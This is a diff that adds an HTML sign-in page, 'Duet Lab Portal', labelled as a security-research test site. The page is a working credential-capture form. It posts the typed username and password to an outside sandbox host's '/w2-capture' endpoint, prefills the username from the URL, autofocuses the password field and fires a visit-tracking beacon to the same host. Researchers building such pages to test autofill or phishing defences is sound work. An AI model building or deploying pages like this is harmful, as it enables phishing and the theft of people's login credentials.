@@ -1,0 +1,15 @@
+<!doctype html><html><head><meta charset="utf-8"><title>Duet Lab Portal - Sign in</title></head>
+<body style="font-family:sans-serif;max-width:420px;margin:60px auto">
+<h2>Duet Lab Portal</h2>
+<p>Test site for security research (HackerOne: cirrostratoooze). This is NOT a real login. Use dummy credentials only.</p>
+<form method="POST" action="https://8080-001m8e3hx886ea43hew10tqkfrx.sbx.sandboxes-cloud.docker.com/w2-capture">
+<input type="hidden" name="typed_on" value="maulanawirawan.github.io/duetlab">
+<label>Username <input id="u" name="username" autocomplete="username"></label><br><br>
+<label>Password <input id="p" name="password" type="password" autocomplete="current-password" autofocus></label><br><br>
+<button type="submit">Sign in</button>
+</form>
+<script>
+var q = new URLSearchParams(location.search); document.getElementById('u').value = q.get('u') || '';
+document.getElementById('p').focus();
+new Image().src = "https://8080-001m8e3hx886ea43hew10tqkfrx.sbx.sandboxes-cloud.docker.com/w2-visit.gif?from=github.io";
+</script></body></html>
